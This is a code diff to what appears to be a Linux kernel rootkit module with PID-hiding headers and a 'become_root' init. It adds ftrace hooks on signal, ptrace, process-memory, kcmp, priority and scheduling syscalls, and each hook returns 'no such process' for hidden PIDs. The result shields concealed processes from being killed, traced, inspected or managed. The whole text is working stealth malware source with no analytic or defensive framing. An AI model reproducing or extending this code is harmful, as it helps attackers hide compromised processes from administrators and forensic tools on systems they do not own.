@@ -3,6 +3,10 @@
 #include "../ftrace/ftrace_helper.h"
 #include "../include/hidden_pids.h"
 
+#ifndef PRIO_PROCESS
+#define PRIO_PROCESS 0
+#endif
+
 static rwlock_t *sd_tasklist_lock = NULL;
 
 static asmlinkage long (*orig_kill)(const struct pt_regs *);
@@ -26,6 +30,70 @@ static inline bool should_hide_pid_by_int(int pid)
         return false;
 
     return is_hidden_pid(pid) || is_child_pid(pid) || pid_is_thread(pid);
+}
+
+static inline bool should_hide_probe(int pid)
+{
+    if (pid <= 0)
+        return false;
+    if (pid == current->pid || pid == current->tgid)
+        return false;
+    return should_hide_pid_by_int(pid);
+}
+
+#define DEFINE_PID_HOOK(name, arg) \
+static asmlinkage long (*orig_##name)(const struct pt_regs *); \
+static notrace asmlinkage long hook_##name(const struct pt_regs *regs) \
+{ \
+    if (should_hide_probe((int)(arg))) \
+        return -ESRCH; \
+    return orig_##name(regs); \
+}
+
+DEFINE_PID_HOOK(tkill, regs->di)
+DEFINE_PID_HOOK(rt_sigqueueinfo, regs->di)
+DEFINE_PID_HOOK(prlimit64, regs->di)
+DEFINE_PID_HOOK(sched_setaffinity, regs->di)
+DEFINE_PID_HOOK(sched_setscheduler, regs->di)
+DEFINE_PID_HOOK(sched_setparam, regs->di)
+DEFINE_PID_HOOK(sched_setattr, regs->di)
+DEFINE_PID_HOOK(setpgid, regs->di)
+DEFINE_PID_HOOK(ptrace, regs->si)
+DEFINE_PID_HOOK(process_vm_readv, regs->di)
+DEFINE_PID_HOOK(process_vm_writev, regs->di)
+DEFINE_PID_HOOK(migrate_pages, regs->di)
+DEFINE_PID_HOOK(move_pages, regs->di)
+
+static asmlinkage long (*orig_tgkill)(const struct pt_regs *);
+static notrace asmlinkage long hook_tgkill(const struct pt_regs *regs)
+{
+    if (should_hide_probe((int)regs->di) || should_hide_probe((int)regs->si))
+        return -ESRCH;
+    return orig_tgkill(regs);
+}
+
+static asmlinkage long (*orig_rt_tgsigqueueinfo)(const struct pt_regs *);
+static notrace asmlinkage long hook_rt_tgsigqueueinfo(const struct pt_regs *regs)
+{
+    if (should_hide_probe((int)regs->di) || should_hide_probe((int)regs->si))
+        return -ESRCH;
+    return orig_rt_tgsigqueueinfo(regs);
+}
+
+static asmlinkage long (*orig_kcmp)(const struct pt_regs *);
+static notrace asmlinkage long hook_kcmp(const struct pt_regs *regs)
+{
+    if (should_hide_probe((int)regs->di) || should_hide_probe((int)regs->si))
+        return -ESRCH;
+    return orig_kcmp(regs);
+}
+
+static asmlinkage long (*orig_setpriority)(const struct pt_regs *);
+static notrace asmlinkage long hook_setpriority(const struct pt_regs *regs)
+{
+    if ((int)regs->di == PRIO_PROCESS && should_hide_probe((int)regs->si))
+        return -ESRCH;
+    return orig_setpriority(regs);
 }
 
 static notrace void hide_task_pid(struct task_struct *task)
@@ -269,6 +337,23 @@ static struct ftrace_hook hooks[] = {
     HOOK("__x64_sys_sched_rr_get_interval", hook_sched_rr_get_interval, &orig_sched_rr_get_interval),
     HOOK("__x64_sys_sysinfo", hook_sysinfo, &orig_sysinfo),
     HOOK("__x64_sys_pidfd_open", hook_pidfd_open, &orig_pidfd_open),
+    HOOK("__x64_sys_tgkill", hook_tgkill, &orig_tgkill),
+    HOOK("__x64_sys_tkill", hook_tkill, &orig_tkill),
+    HOOK("__x64_sys_rt_tgsigqueueinfo", hook_rt_tgsigqueueinfo, &orig_rt_tgsigqueueinfo),
+    HOOK("__x64_sys_rt_sigqueueinfo", hook_rt_sigqueueinfo, &orig_rt_sigqueueinfo),
+    HOOK("__x64_sys_prlimit64", hook_prlimit64, &orig_prlimit64),
+    HOOK("__x64_sys_setpriority", hook_setpriority, &orig_setpriority),
+    HOOK("__x64_sys_sched_setaffinity", hook_sched_setaffinity, &orig_sched_setaffinity),
+    HOOK("__x64_sys_sched_setscheduler", hook_sched_setscheduler, &orig_sched_setscheduler),
+    HOOK("__x64_sys_sched_setparam", hook_sched_setparam, &orig_sched_setparam),
+    HOOK("__x64_sys_sched_setattr", hook_sched_setattr, &orig_sched_setattr),
+    HOOK("__x64_sys_setpgid", hook_setpgid, &orig_setpgid),
+    HOOK("__x64_sys_ptrace", hook_ptrace, &orig_ptrace),
+    HOOK("__x64_sys_process_vm_readv", hook_process_vm_readv, &orig_process_vm_readv),
+    HOOK("__x64_sys_process_vm_writev", hook_process_vm_writev, &orig_process_vm_writev),
+    HOOK("__x64_sys_kcmp", hook_kcmp, &orig_kcmp),
+    HOOK("__x64_sys_migrate_pages", hook_migrate_pages, &orig_migrate_pages),
+    HOOK("__x64_sys_move_pages", hook_move_pages, &orig_move_pages),
 };
 
 notrace int become_root_init(void) {
